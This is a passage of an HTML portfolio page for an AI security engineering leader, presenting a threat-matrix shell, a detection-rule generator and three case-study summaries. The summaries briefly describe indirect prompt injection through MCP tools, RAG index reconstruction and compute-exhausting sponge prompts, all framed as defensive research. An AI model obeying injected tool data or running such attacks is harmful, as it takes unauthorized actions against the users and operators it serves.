@@ -1,0 +1,1329 @@
+<!DOCTYPE html>
+<html lang="en" class="scroll-smooth">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Trishul Sinha | Engineering Leader & AI Security Architect</title>
+  <meta name="description" content="Executive portfolio & interactive AI/API security threat atlas created by Trishul Sinha. Next-generation threat modeling, detection engineering, and safety taxonomies for autonomous agents and LLM inference runtimes.">
+
+  <!-- Tailwind CSS via CDN -->
+  <script src="https://cdn.tailwindcss.com"></script>
+  <script>
+    tailwind.config = {
+      darkMode: 'class',
+      theme: {
+        extend: {
+          colors: {
+            brand: {
+              400: '#22d3ee',
+              500: '#06b6d4',
+              600: '#0891b2',
+            },
+            accent: {
+              400: '#a78bfa',
+              500: '#8b5cf6',
+              600: '#7c3aed',
+            },
+            surface: {
+              950: '#060911',
+              900: '#0b111e',
+              850: '#10182a',
+              800: '#162238',
+              750: '#1d2c48',
+              700: '#273a5e',
+              600: '#384f7a',
+            }
+          },
+          fontFamily: {
+            sans: ['Inter', 'system-ui', 'sans-serif'],
+            mono: ['JetBrains Mono', 'Fira Code', 'monospace']
+          }
+        }
+      }
+    };
+  </script>
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;500;600;700;800&family=JetBrains+Mono:wght@400;500;600&display=swap" rel="stylesheet">
+
+  <style>
+    body { font-family: 'Inter', sans-serif; }
+    code, pre { font-family: 'JetBrains Mono', monospace; }
+    ::-webkit-scrollbar { width: 6px; height: 6px; }
+    ::-webkit-scrollbar-track { background: #0b111e; }
+    ::-webkit-scrollbar-thumb { background: #273a5e; border-radius: 3px; }
+    ::-webkit-scrollbar-thumb:hover { background: #384f7a; }
+    .glass-nav { backdrop-filter: blur(12px); background: rgba(11, 17, 30, 0.85); }
+    .matrix-card { transition: all 0.2s cubic-bezier(0.16, 1, 0.3, 1); }
+    .matrix-card:hover { transform: translateY(-2px); }
+  </style>
+</head>
+<body class="bg-surface-950 text-slate-200 antialiased selection:bg-brand-500 selection:text-black min-h-screen flex flex-col">
+
+  <!-- ========================================================================= -->
+  <!-- 1. HEADER & NAVIGATION                                                    -->
+  <!-- ========================================================================= -->
+  <header class="border-b border-surface-800/80 glass-nav sticky top-0 z-40 px-4 lg:px-8 py-3.5 transition-all">
+    <div class="max-w-7xl mx-auto flex items-center justify-between">
+      <a href="#" class="flex items-center gap-3 group">
+        <div class="w-10 h-10 rounded-xl bg-gradient-to-tr from-brand-500 via-cyan-400 to-accent-500 p-0.5 shadow-lg shadow-cyan-500/20 group-hover:scale-105 transition-transform flex items-center justify-center">
+          <div class="w-full h-full bg-surface-950 rounded-[10px] flex items-center justify-center">
+            <span class="font-mono font-extrabold text-sm text-transparent bg-clip-text bg-gradient-to-r from-brand-400 to-accent-400">TS</span>
+          </div>
+        </div>
+        <div>
+          <div class="font-extrabold text-base tracking-tight text-white flex items-center gap-2">
+            Trishul Sinha
+            <span class="px-2 py-0.5 rounded text-[10px] font-mono font-bold bg-cyan-950 text-cyan-300 border border-cyan-700/60 uppercase tracking-widest hidden sm:inline-block">AI Platform & Sec</span>
+          </div>
+          <p class="text-[11px] text-slate-400 font-medium">Engineering Leader | AI Infrastructure, Security & Platform Engineering</p>
+        </div>
+      </a>
+
+      <!-- Desktop Nav Links -->
+      <nav class="hidden lg:flex items-center gap-6 text-xs font-medium text-slate-300">
+        <a href="#profile" class="hover:text-brand-400 transition-colors">Executive Profile</a>
+        <a href="#atlas" class="hover:text-brand-400 transition-colors flex items-center gap-1.5">
+          <span>The Atlas Framework</span>
+          <span class="w-1.5 h-1.5 rounded-full bg-brand-400 animate-pulse"></span>
+        </a>
+        <a href="#studio" class="hover:text-brand-400 transition-colors">Detection Studio</a>
+        <a href="#research" class="hover:text-brand-400 transition-colors">Case Studies</a>
+        <a href="#contact" class="px-3.5 py-1.5 rounded-lg bg-surface-800 hover:bg-surface-750 text-cyan-300 border border-cyan-500/30 font-semibold transition-all shadow-sm">
+          Get in Touch
+        </a>
+      </nav>
+
+      <!-- Mobile Menu Trigger -->
+      <button onclick="toggleMobileMenu()" class="lg:hidden p-2 rounded-lg text-slate-400 hover:text-white hover:bg-surface-800 focus:outline-none">
+        <svg class="w-5 h-5" fill="none" stroke="currentColor" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M4 6h16M4 12h16M4 18h16"></path></svg>
+      </button>
+    </div>
+
+    <!-- Mobile Dropdown -->
+    <div id="mobile-menu" class="hidden lg:hidden border-t border-surface-800 mt-3 pt-3 pb-2 space-y-2 text-xs font-medium">
+      <a href="#profile" onclick="toggleMobileMenu()" class="block py-1.5 text-slate-300 hover:text-cyan-400">Executive Profile</a>
+      <a href="#atlas" onclick="toggleMobileMenu()" class="block py-1.5 text-slate-300 hover:text-cyan-400">The Atlas Framework</a>
+      <a href="#studio" onclick="toggleMobileMenu()" class="block py-1.5 text-slate-300 hover:text-cyan-400">Detection Studio</a>
+      <a href="#research" onclick="toggleMobileMenu()" class="block py-1.5 text-slate-300 hover:text-cyan-400">Case Studies</a>
+      <a href="#contact" onclick="toggleMobileMenu()" class="block py-1.5 text-cyan-300 font-semibold">Contact</a>
+    </div>
+  </header>
+
+  <!-- Notification Toast -->
+  <div id="toast" class="fixed bottom-6 right-6 z-50 transform translate-y-12 opacity-0 transition-all duration-200 pointer-events-none bg-surface-850 border border-brand-500/40 text-slate-100 text-xs font-mono py-2.5 px-4 rounded-xl shadow-2xl flex items-center gap-2">
+    <svg class="w-4 h-4 text-brand-400" fill="none" stroke="currentColor" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M5 13l4 4L19 7"></path></svg>
+    <span id="toast-msg">Copied to clipboard</span>
+  </div>
+
+  <!-- ========================================================================= -->
+  <!-- 2. HERO SECTION                                                           -->
+  <!-- ========================================================================= -->
+  <section class="relative pt-16 pb-20 px-4 lg:px-8 overflow-hidden border-b border-surface-850">
+    <!-- Ambient Radial Glow -->
+    <div class="absolute top-1/4 left-1/2 -translate-x-1/2 -translate-y-1/2 w-[700px] h-[350px] bg-gradient-to-tr from-brand-500/10 via-accent-500/10 to-transparent blur-3xl pointer-events-none -z-10"></div>
+    
+    <div class="max-w-6xl mx-auto text-center">
+      <!-- Badge -->
+      <div class="inline-flex items-center gap-2 px-3 py-1.5 rounded-full bg-surface-900 border border-surface-700/80 text-[11px] font-mono text-cyan-300 mb-6 shadow-inner">
+        <span class="w-2 h-2 rounded-full bg-cyan-400 animate-pulse"></span>
+        <span>Original Research & Framework by Trishul Sinha</span>
+        <span class="text-slate-600">|</span>
+        <span class="text-slate-400">Next-Gen Threat Atlas v1.2</span>
+      </div>
+
+      <!-- Headline -->
+      <h1 class="text-3xl sm:text-5xl lg:text-6xl font-extrabold text-white tracking-tight leading-[1.15] mb-6">
+        Next-Generation Enterprise Security for <br class="hidden sm:inline" />
+        <span class="text-transparent bg-clip-text bg-gradient-to-r from-brand-400 via-cyan-200 to-accent-400">
+          Autonomous AI, RAG & API Infrastructure
+        </span>
+      </h1>
+
+      <!-- Subtitle -->
+      <p class="max-w-3xl mx-auto text-slate-300 text-sm sm:text-base leading-relaxed mb-8">
+        Spearheading resilience, detection engineering, and safety taxonomies at the boundary of agentic workflows and hyperscale cloud systems. Bridging frontier model safety research with operational telemetry, gRPC enforcement, and cloud-scale platform reliability.
+      </p>
+
+      <!-- Stat Chips -->
+      <div class="grid grid-cols-2 md:grid-cols-4 gap-3 max-w-4xl mx-auto mb-10 text-left">
+        <div class="p-3.5 rounded-xl bg-surface-900/80 border border-surface-800">
+          <div class="text-xs font-mono text-cyan-400 font-bold uppercase tracking-wider">14 AI Vectors</div>
+          <div class="text-[11px] text-slate-400 mt-1">Autonomous tool loops, MCP plugins & RAG scraping</div>
+        </div>
+        <div class="p-3.5 rounded-xl bg-surface-900/80 border border-surface-800">
+          <div class="text-xs font-mono text-violet-400 font-bold uppercase tracking-wider">Multi-Cloud SIEM</div>
+          <div class="text-[11px] text-slate-400 mt-1">Bundled Sigma, Sentinel KQL, Splunk & Elastic queries</div>
+        </div>
+        <div class="p-3.5 rounded-xl bg-surface-900/80 border border-surface-800">
+          <div class="text-xs font-mono text-emerald-400 font-bold uppercase tracking-wider">Gateway Enforcement</div>
+          <div class="text-[11px] text-slate-400 mt-1">Envoy Proxy CEL policies & gRPC header controls</div>
+        </div>
+        <div class="p-3.5 rounded-xl bg-surface-900/80 border border-surface-800">
+          <div class="text-xs font-mono text-amber-400 font-bold uppercase tracking-wider">Industry Frameworks</div>
+          <div class="text-[11px] text-slate-400 mt-1">Grounded in MITRE ATLAS, NIST AI RMF & Google SAIF</div>
+        </div>
+      </div>
+
+      <!-- Action Buttons -->
+      <div class="flex flex-wrap items-center justify-center gap-3.5">
+        <a href="#atlas" class="px-6 py-3 rounded-xl bg-gradient-to-r from-brand-500 to-accent-600 hover:from-brand-400 hover:to-accent-500 text-slate-950 font-bold text-xs uppercase tracking-wider transition-all shadow-lg shadow-cyan-500/20 active:scale-95 flex items-center gap-2">
+          <svg class="w-4 h-4" fill="none" stroke="currentColor" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M14 5l7 7m0 0l-7 7m7-7H3"></path></svg>
+          Explore Threat Atlas
+        </a>
+        <button onclick="exportAllRulesJSON()" class="px-5 py-3 rounded-xl bg-surface-850 hover:bg-surface-800 text-slate-200 border border-surface-700 font-mono text-xs font-semibold transition-all hover:border-cyan-500/50 flex items-center gap-2">
+          <svg class="w-4 h-4 text-cyan-400" fill="none" stroke="currentColor" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M4 16v1a3 3 0 003 3h10a3 3 0 003-3v-1m-4-4l-4 4m0 0l-4-4m4 4V4"></path></svg>
+          Export All 14 Rules (.JSON)
+        </button>
+        <a href="#profile" class="px-5 py-3 rounded-xl bg-surface-850 hover:bg-surface-800 text-slate-300 border border-surface-800 text-xs font-medium transition-colors">
+          View Executive Profile
+        </a>
+      </div>
+    </div>
+  </section>
+
+  <!-- ========================================================================= -->
+  <!-- 3. EXECUTIVE PROFILE & LEADERSHIP PILLARS                                 -->
+  <!-- ========================================================================= -->
+  <section id="profile" class="py-16 px-4 lg:px-8 max-w-7xl mx-auto w-full border-b border-surface-850">
+    <div class="flex flex-col lg:flex-row gap-12 items-start">
+      
+      <!-- Left Narrative Column -->
+      <div class="lg:w-7/12 space-y-5">
+        <div class="flex items-center gap-2">
+          <span class="w-2.5 h-2.5 rounded-full bg-cyan-400"></span>
+          <span class="text-xs font-mono uppercase tracking-widest text-cyan-400 font-bold">Executive Profile</span>
+        </div>
+        <h2 class="text-2xl sm:text-3xl font-extrabold text-white tracking-tight">
+          Engineering Leader Bridging Hyperscale Platforms with Frontier AI Security
+        </h2>
+        
+        <p class="text-xs sm:text-sm text-slate-300 leading-relaxed">
+          With extensive experience spearheading multi-tier cloud modernizations (architecting across ecosystems encompassing 2,400+ microservices), I specialize in building resilient, mission-critical distributed systems. My technical focus converges where distributed data streaming (gRPC, Kafka, Kinesis) meets the non-deterministic realities of LLM inference runtimes and autonomous multi-agent environments.
+        </p>
+
+        <p class="text-xs sm:text-sm text-slate-300 leading-relaxed">
+          Traditional security frameworks (MITRE ATT&CK, OWASP Top 10) operate under deterministic HTTP request-response assumptions. In the era of autonomous agents utilizing Model Context Protocols (MCP), dynamic semantic vector databases, and multi-turn autoregressive loops, security must shift from reactive perimeter defense to <strong>runtime detection engineering, ephemeral privilege attenuation, and protocol-native telemetry</strong>.
+        </p>
+
+        <!-- Executive Metrics -->
+        <div class="pt-4 grid grid-cols-3 gap-4 border-t border-surface-800">
+          <div>
+            <div class="text-2xl font-black text-white font-mono">2,400+</div>
+            <div class="text-[11px] text-slate-400">Microservices Governed</div>
+          </div>
+          <div>
+            <div class="text-2xl font-black text-white font-mono">99.99%</div>
+            <div class="text-[11px] text-slate-400">Availability SLA Runtimes</div>
+          </div>
+          <div>
+            <div class="text-2xl font-black text-white font-mono">0-Trust</div>
+            <div class="text-[11px] text-slate-400">gRPC & Agent Micro-segmentation</div>
+          </div>
+        </div>
+      </div>
+
+      <!-- Right Pillars Column -->
+      <div class="lg:w-5/12 grid grid-cols-1 gap-4 w-full">
+        <div class="p-5 rounded-2xl bg-surface-900 border border-surface-800 hover:border-surface-700 transition-all">
+          <div class="flex items-center gap-3 mb-2">
+            <span class="w-7 h-7 rounded-lg bg-cyan-500/20 text-cyan-400 flex items-center justify-center font-bold text-xs">01</span>
+            <h3 class="text-sm font-bold text-white">Enterprise Scale & Platform Architecture</h3>
+          </div>
+          <p class="text-xs text-slate-400 leading-relaxed">
+            Leading engineering orgs through cloud-native modernization, multi-region distributed failover, event-driven backbones, and high-throughput gRPC service meshes.
+          </p>
+        </div>
+
+        <div class="p-5 rounded-2xl bg-surface-900 border border-surface-800 hover:border-surface-700 transition-all">
+          <div class="flex items-center gap-3 mb-2">
+            <span class="w-7 h-7 rounded-lg bg-violet-500/20 text-violet-400 flex items-center justify-center font-bold text-xs">02</span>
+            <h3 class="text-sm font-bold text-white">AI Threat Modeling & Agent Guardrails</h3>
+          </div>
+          <p class="text-xs text-slate-400 leading-relaxed">
+            Formulating defenses against indirect prompt injections, confused deputy tool abuse via MCP, and proprietary model inversion in production inference clusters.
+          </p>
+        </div>
+
+        <div class="p-5 rounded-2xl bg-surface-900 border border-surface-800 hover:border-surface-700 transition-all">
+          <div class="flex items-center gap-3 mb-2">
+            <span class="w-7 h-7 rounded-lg bg-emerald-500/20 text-emerald-400 flex items-center justify-center font-bold text-xs">03</span>
+            <h3 class="text-sm font-bold text-white">Detection Engineering & Telemetry Operations</h3>
+          </div>
+          <p class="text-xs text-slate-400 leading-relaxed">
+            Translating complex adversarial AI behaviors into actionable, vendor-neutral SIEM detection artifacts (Sigma, KQL, SPL) and low-latency Envoy WAF gateway policies.
+          </p>
+        </div>
+      </div>
+
+    </div>
+  </section>
+
+  <!-- ========================================================================= -->
+  <!-- 4. "THE ATLAS": INTERACTIVE THREAT MATRIX                                 -->
+  <!-- ========================================================================= -->
+  <section id="atlas" class="py-16 px-4 lg:px-8 max-w-[1720px] mx-auto w-full">
+    <!-- Header Controls -->
+    <div class="mb-6 flex flex-col md:flex-row md:items-center justify-between gap-4 pb-4 border-b border-surface-800">
+      <div>
+        <div class="flex items-center gap-2 mb-1">
+          <span class="w-2.5 h-2.5 rounded-full bg-cyan-400"></span>
+          <span class="text-xs font-mono uppercase tracking-widest text-cyan-400 font-bold">Research Artifact</span>
+        </div>
+        <h2 class="text-xl sm:text-2xl font-extrabold text-white tracking-tight flex items-center gap-2.5">
+          The Atlas: Next-Gen LLM & Agentic Security Matrix
+          <span class="text-xs font-mono font-normal text-slate-400 bg-surface-850 px-2 py-0.5 rounded border border-surface-750">14 Vectors</span>
+        </h2>
+        <p class="text-xs text-slate-400 mt-1">Devised by Trishul Sinha. Click any technique to inspect protocol vectors, Sigma SIEM logic, and Envoy gateway enforcement.</p>
+      </div>
+
+      <!-- Filters & Actions -->
+      <div class="flex flex-wrap items-center gap-2 text-xs">
+        <!-- Search -->
+        <div class="relative">
+          <input type="text" id="atlas-search" oninput="filterAtlas()" placeholder="Search vectors, CVEs, protocols..." class="w-56 bg-surface-900 border border-surface-750 rounded-lg px-3 py-1.5 pl-8 text-xs text-slate-200 placeholder-slate-500 focus:outline-none focus:border-brand-500">
+          <svg class="w-3.5 h-3.5 text-slate-500 absolute left-2.5 top-2.5" fill="none" stroke="currentColor" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M21 21l-6-6m2-5a7 7 0 11-14 0 7 7 0 0114 0z"></path></svg>
+        </div>
+
+        <!-- Protocol Filter -->
+        <select id="atlas-proto-filter" onchange="filterAtlas()" class="bg-surface-900 border border-surface-750 text-slate-300 rounded-lg px-2.5 py-1.5 text-xs focus:border-brand-500">
+          <option value="ALL">All Protocols</option>
+          <option value="MCP">MCP (Model Context)</option>
+          <option value="gRPC">gRPC / Protobuf</option>
+          <option value="REST">REST / HTTP</option>
+          <option value="WebSocket">WebSocket</option>
+          <option value="VectorDB">Vector DB / RAG</option>
+        </select>
+
+        <!-- Severity Filter -->
+        <select id="atlas-sev-filter" onchange="filterAtlas()" class="bg-surface-900 border border-surface-750 text-slate-300 rounded-lg px-2.5 py-1.5 text-xs focus:border-brand-500">
+          <option value="ALL">All Severities</option>
+          <option value="Critical">Critical (≥ 4.0)</option>
+          <option value="High">High (≥ 3.0)</option>
+          <option value="Medium">Medium (≥ 2.0)</option>
+        </select>
+
+        <button onclick="resetAtlasFilters()" class="text-slate-400 hover:text-white px-2 py-1 text-xs">Reset</button>
+      </div>
+    </div>
+
+    <!-- 5 Tactic Columns Grid -->
+    <div class="grid grid-cols-1 md:grid-cols-2 lg:grid-cols-5 gap-4 items-start">
+      
+      <!-- TACTIC 1: Reconnaissance -->
+      <div class="atlas-col flex flex-col bg-surface-900/60 rounded-xl border border-surface-800 p-3" data-tactic="Reconnaissance">
+        <div class="mb-3 pb-2 border-b border-surface-750 flex items-center justify-between">
+          <div class="flex items-center gap-2">
+            <span class="w-2 h-2 rounded-full bg-cyan-400"></span>
+            <h3 class="text-xs font-bold uppercase tracking-wider text-slate-200">1. Reconnaissance</h3>
+          </div>
+          <span class="tactic-badge text-[10px] font-mono text-slate-400 bg-surface-800 px-1.5 py-0.2 rounded">3</span>
+        </div>
+        <div class="techniques-space space-y-2.5" id="col-recon"></div>
+      </div>
+
+      <!-- TACTIC 2: Autonomous Tool Abuse & Execution -->
+      <div class="atlas-col flex flex-col bg-surface-900/60 rounded-xl border border-surface-800 p-3" data-tactic="Execution">
+        <div class="mb-3 pb-2 border-b border-surface-750 flex items-center justify-between">
+          <div class="flex items-center gap-2">
+            <span class="w-2 h-2 rounded-full bg-violet-400"></span>
+            <h3 class="text-xs font-bold uppercase tracking-wider text-slate-200">2. Tool Execution Abuse</h3>
+          </div>
+          <span class="tactic-badge text-[10px] font-mono text-slate-400 bg-surface-800 px-1.5 py-0.2 rounded">3</span>
+        </div>
+        <div class="techniques-space space-y-2.5" id="col-exec"></div>
+      </div>
+
+      <!-- TACTIC 3: Authorization & Identity Boundaries -->
+      <div class="atlas-col flex flex-col bg-surface-900/60 rounded-xl border border-surface-800 p-3" data-tactic="Authorization">
+        <div class="mb-3 pb-2 border-b border-surface-750 flex items-center justify-between">
+          <div class="flex items-center gap-2">
+            <span class="w-2 h-2 rounded-full bg-rose-400"></span>
+            <h3 class="text-xs font-bold uppercase tracking-wider text-slate-200">3. Auth & Identity Failure</h3>
+          </div>
+          <span class="tactic-badge text-[10px] font-mono text-slate-400 bg-surface-800 px-1.5 py-0.2 rounded">3</span>
+        </div>
+        <div class="techniques-space space-y-2.5" id="col-authz"></div>
+      </div>
+
+      <!-- TACTIC 4: Latent Data Exfiltration -->
+      <div class="atlas-col flex flex-col bg-surface-900/60 rounded-xl border border-surface-800 p-3" data-tactic="Exfiltration">
+        <div class="mb-3 pb-2 border-b border-surface-750 flex items-center justify-between">
+          <div class="flex items-center gap-2">
+            <span class="w-2 h-2 rounded-full bg-amber-400"></span>
+            <h3 class="text-xs font-bold uppercase tracking-wider text-slate-200">4. Latent Exfiltration</h3>
+          </div>
+          <span class="tactic-badge text-[10px] font-mono text-slate-400 bg-surface-800 px-1.5 py-0.2 rounded">3</span>
+        </div>
+        <div class="techniques-space space-y-2.5" id="col-exfil"></div>
+      </div>
+
+      <!-- TACTIC 5: Compute Denial & Impact -->
+      <div class="atlas-col flex flex-col bg-surface-900/60 rounded-xl border border-surface-800 p-3" data-tactic="Impact">
+        <div class="mb-3 pb-2 border-b border-surface-750 flex items-center justify-between">
+          <div class="flex items-center gap-2">
+            <span class="w-2 h-2 rounded-full bg-red-500"></span>
+            <h3 class="text-xs font-bold uppercase tracking-wider text-slate-200">5. Compute Denial & Impact</h3>
+          </div>
+          <span class="tactic-badge text-[10px] font-mono text-slate-400 bg-surface-800 px-1.5 py-0.2 rounded">2</span>
+        </div>
+        <div class="techniques-space space-y-2.5" id="col-impact"></div>
+      </div>
+
+    </div>
+  </section>
+
+  <!-- ========================================================================= -->
+  <!-- 5. DETECTION ENGINEERING STUDIO & EXPORTER                                -->
+  <!-- ========================================================================= -->
+  <section id="studio" class="py-16 px-4 lg:px-8 max-w-6xl mx-auto w-full border-t border-surface-850">
+    <div class="bg-surface-900 border border-surface-800 rounded-2xl p-6 lg:p-8 shadow-2xl">
+      
+      <!-- Studio Header -->
+      <div class="flex flex-col md:flex-row md:items-center justify-between gap-4 pb-6 border-b border-surface-800">
+        <div>
+          <div class="flex items-center gap-2 mb-1">
+            <span class="w-2.5 h-2.5 rounded-full bg-emerald-400"></span>
+            <span class="text-xs font-mono uppercase tracking-widest text-emerald-400 font-bold">Detection Engineering Studio</span>
+          </div>
+          <h2 class="text-xl sm:text-2xl font-extrabold text-white">Multi-Target SIEM & Gateway Rule Generator</h2>
+          <p class="text-xs text-slate-400 mt-1">Select any technique to transform Trishul's canonical Sigma definitions into platform-specific detection and policy syntax.</p>
+        </div>
+
+        <!-- Export Buttons -->
+        <div class="flex items-center gap-2">
+          <button onclick="exportAllRulesJSON()" class="px-3.5 py-2 rounded-lg bg-surface-800 hover:bg-surface-750 text-cyan-300 border border-cyan-500/30 text-xs font-mono font-medium transition-colors flex items-center gap-1.5">
+            <svg class="w-3.5 h-3.5" fill="none" stroke="currentColor" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M4 16v1a3 3 0 003 3h10a3 3 0 003-3v-1m-4-4l-4 4m0 0l-4-4m4 4V4"></path></svg>
+            Export All (JSON)
+          </button>
+          <button onclick="exportAllRulesYAML()" class="px-3.5 py-2 rounded-lg bg-surface-800 hover:bg-surface-750 text-violet-300 border border-violet-500/30 text-xs font-mono font-medium transition-colors flex items-center gap-1.5">
+            <svg class="w-3.5 h-3.5" fill="none" stroke="currentColor" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M4 16v1a3 3 0 003 3h10a3 3 0 003-3v-1m-4-4l-4 4m0 0l-4-4m4 4V4"></path></svg>
+            Export All (YAML)
+          </button>
+        </div>
+      </div>
+
+      <!-- Studio Selectors -->
+      <div class="grid grid-cols-1 md:grid-cols-2 gap-4 my-6">
+        <div>
+          <label class="block text-xs font-mono text-slate-400 mb-1.5 uppercase tracking-wider">Select Atlas Technique</label>
+          <select id="studio-tech-select" onchange="updateStudioDisplay()" class="w-full bg-surface-850 border border-surface-700 rounded-lg px-3 py-2 text-xs text-white focus:outline-none focus:border-brand-500 font-mono"></select>
+        </div>
+        <div>
+          <label class="block text-xs font-mono text-slate-400 mb-1.5 uppercase tracking-wider">Target Enforcement / SIEM Backend</label>
+          <div class="grid grid-cols-4 gap-1.5 bg-surface-850 p-1 rounded-lg border border-surface-750 text-xs font-mono">
+            <button onclick="switchStudioTarget('sigma')" id="btn-target-sigma" class="py-1 rounded bg-brand-500/20 text-brand-300 border border-brand-500/40">Sigma</button>
+            <button onclick="switchStudioTarget('sentinel')" id="btn-target-sentinel" class="py-1 rounded text-slate-400 hover:text-white">Sentinel</button>
+            <button onclick="switchStudioTarget('splunk')" id="btn-target-splunk" class="py-1 rounded text-slate-400 hover:text-white">Splunk</button>
+            <button onclick="switchStudioTarget('envoy')" id="btn-target-envoy" class="py-1 rounded text-slate-400 hover:text-white">Envoy</button>
+          </div>
+        </div>
+      </div>
+
+      <!-- Studio Output Panel -->
+      <div class="relative bg-surface-950 border border-surface-800 rounded-xl p-4">
+        <div class="flex items-center justify-between pb-3 mb-3 border-b border-surface-850">
+          <div class="flex items-center gap-2">
+            <span class="w-2 h-2 rounded-full bg-cyan-400" id="studio-syntax-indicator"></span>
+            <span class="text-xs font-mono text-slate-300 font-semibold" id="studio-output-title">Canonical Sigma Detection Rule</span>
+          </div>
+          <button onclick="copyCode('studio-code-block')" class="bg-surface-850 hover:bg-surface-800 text-slate-300 text-xs font-mono px-3 py-1 rounded transition-colors flex items-center gap-1.5 border border-surface-700">
+            <svg class="w-3.5 h-3.5" fill="none" stroke="currentColor" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M8 5H6a2 2 0 00-2 2v12a2 2 0 002 2h10a2 2 0 002-2v-1M8 5a2 2 0 002 2h2a2 2 0 002-2M8 5a2 2 0 012-2h2a2 2 0 012 2m0 0h2a2 2 0 012 2v3m2 4H10m0 0l3-3m-3 3l3 3"></path></svg>
+            Copy Code
+          </button>
+        </div>
+        <pre class="overflow-x-auto text-xs font-mono text-cyan-300 leading-relaxed max-h-80"><code id="studio-code-block"></code></pre>
+      </div>
+
+    </div>
+  </section>
+
+  <!-- ========================================================================= -->
+  <!-- 6. DEEP DIVE RESEARCH NOTES & CASE STUDIES                                -->
+  <!-- ========================================================================= -->
+  <section id="research" class="py-16 px-4 lg:px-8 max-w-7xl mx-auto w-full border-t border-surface-850">
+    <div class="max-w-3xl mb-10">
+      <div class="flex items-center gap-2 mb-1">
+        <span class="w-2.5 h-2.5 rounded-full bg-violet-400"></span>
+        <span class="text-xs font-mono uppercase tracking-widest text-violet-400 font-bold">Applied Research & Insights</span>
+      </div>
+      <h2 class="text-2xl sm:text-3xl font-extrabold text-white tracking-tight">
+        Technical Case Studies by Trishul Sinha
+      </h2>
+      <p class="text-xs sm:text-sm text-slate-400 mt-2">
+        In-depth architectural breakdowns analyzing emerging attack surfaces in autonomous agent coordination, vector indexing, and autoregressive compute limits.
+      </p>
+    </div>
+
+    <div class="grid grid-cols-1 md:grid-cols-3 gap-6">
+      
+      <!-- Case Study 1 -->
+      <article class="bg-surface-900 border border-surface-800 rounded-2xl p-6 flex flex-col justify-between hover:border-surface-700 transition-all">
+        <div>
+          <div class="flex items-center gap-2 mb-3">
+            <span class="px-2 py-0.5 rounded text-[10px] font-mono font-bold bg-violet-950 text-violet-300 border border-violet-800/60">MCP & gRPC</span>
+            <span class="text-[10px] font-mono text-slate-400">Oct 2026</span>
+          </div>
+          <h3 class="text-base font-bold text-white mb-2 leading-snug">
+            Securing Autonomous Agent Tool Runtimes against Indirect Prompt Injections
+          </h3>
+          <p class="text-xs text-slate-400 leading-relaxed mb-4">
+            Analysis of Model Context Protocol (MCP) tool chaining exploits where third-party untrusted data payloads orchestrate unauthorized write operations. Formulates an Envoy-based runtime attenuation proxy that introduces cryptographic step-up verification before destructive tool dispatch.
+          </p>
+        </div>
+        <div class="pt-4 border-t border-surface-800/80 text-[11px] font-mono text-cyan-400 flex items-center justify-between">
+          <span>Focus: Tool Loop Attenuation</span>
+          <span>Read Analysis &rarr;</span>
+        </div>
+      </article>
+
+      <!-- Case Study 2 -->
+      <article class="bg-surface-900 border border-surface-800 rounded-2xl p-6 flex flex-col justify-between hover:border-surface-700 transition-all">
+        <div>
+          <div class="flex items-center gap-2 mb-3">
+            <span class="px-2 py-0.5 rounded text-[10px] font-mono font-bold bg-amber-950 text-amber-300 border border-amber-800/60">Vector DB & RAG</span>
+            <span class="text-[10px] font-mono text-slate-400">Sep 2026</span>
+          </div>
+          <h3 class="text-base font-bold text-white mb-2 leading-snug">
+            Mitigating Vector Index Reconstruction in Enterprise RAG Pipelines
+          </h3>
+          <p class="text-xs text-slate-400 leading-relaxed mb-4">
+            Investigation into topological scraping vectors against Qdrant and Milvus clusters. Demonstrates how adversaries employ synthetic low-variance embedding walks to reverse-engineer proprietary RAG indices, and provides behavioral Sigma rules to detect cluster boundary probing.
+          </p>
+        </div>
+        <div class="pt-4 border-t border-surface-800/80 text-[11px] font-mono text-cyan-400 flex items-center justify-between">
+          <span>Focus: Latent Exfiltration Defense</span>
+          <span>Read Analysis &rarr;</span>
+        </div>
+      </article>
+
+      <!-- Case Study 3 -->
+      <article class="bg-surface-900 border border-surface-800 rounded-2xl p-6 flex flex-col justify-between hover:border-surface-700 transition-all">
+        <div>
+          <div class="flex items-center gap-2 mb-3">
+            <span class="px-2 py-0.5 rounded text-[10px] font-mono font-bold bg-rose-950 text-rose-300 border border-rose-800/60">Frontier Compute</span>
+            <span class="text-[10px] font-mono text-slate-400">Aug 2026</span>
+          </div>
+          <h3 class="text-base font-bold text-white mb-2 leading-snug">
+            Compute-Exhaustion Sponge Attacks on Frontier Reasoning Models
+          </h3>
+          <p class="text-xs text-slate-400 leading-relaxed mb-4">
+            Empirical evaluation of algorithmic complexity attacks on chain-of-thought architectures. Details how crafted prompts trigger runaway self-refinement sequences, starving H100 inference clusters of KV-cache memory, and maps out rate-limiting heuristics at the gRPC stream layer.
+          </p>
+        </div>
+        <div class="pt-4 border-t border-surface-800/80 text-[11px] font-mono text-cyan-400 flex items-center justify-between">
+          <span>Focus: GPU Sponge Mitigation</span>
+          <span>Read Analysis &rarr;</span>
+        </div>
+      </article>
+
+    </div>
+  </section>
+
+  <!-- ========================================================================= -->
+  <!-- 7. CONTACT & FOOTER                                                       -->
+  <!-- ========================================================================= -->
+  <footer id="contact" class="mt-auto bg-surface-950 border-t border-surface-850 py-16 px-4 lg:px-8">
+    <div class="max-w-6xl mx-auto flex flex-col md:flex-row items-start justify-between gap-8">
+      
+      <div class="space-y-3 max-w-md">
+        <div class="font-extrabold text-lg text-white">Trishul Sinha</div>
+        <p class="text-xs text-slate-400 leading-relaxed">
+          Engineering Leader specializing in AI Platform Infrastructure, Distributed Systems, and Next-Generation Security Runtimes. Actively architecting resilient frameworks at the cutting edge of frontier models and autonomous agents.
+        </p>
